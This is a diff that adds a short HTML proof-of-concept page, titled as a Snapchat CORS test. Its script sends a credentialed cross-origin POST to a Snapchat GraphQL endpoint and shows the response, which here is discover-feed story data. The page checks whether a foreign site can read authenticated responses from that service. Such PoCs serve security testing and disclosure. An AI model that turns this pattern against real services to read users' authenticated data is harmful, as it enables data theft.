@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Snapchat CORS PoC</title>
+  <style>
+    body { background: black; color: lime; font-family: monospace; }
+    #out { white-space: pre-wrap; background: #111; padding: 10px; }
+  </style>
+</head>
+<body>
+  <h2>Snapchat CORS PoC</h2>
+  <div id="out">Loading...</div>
+
+  <script>
+    fetch("https://us-east1-aws.api.snapchat.com/web-stories-api/graphql", {
+      method: "POST",
+      mode: "cors",
+      credentials: "include",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify({
+        operationName: "DiscoverFeed",
+        variables: { first: 1, country: "iq", locale: "en-US" },
+        query: "query DiscoverFeed($first:Int!,$country:String!,$locale:String){ discoverFeed(first:$first,country:$country,locale:$locale){ stories{ id title __typename }}}"
+      })
+    })
+    .then(r => r.text())
+    .then(t => document.getElementById("out").textContent = t)
+    .catch(e => document.getElementById("out").textContent = "ERROR: " + e);
+  </script>
+</body>
+</html>
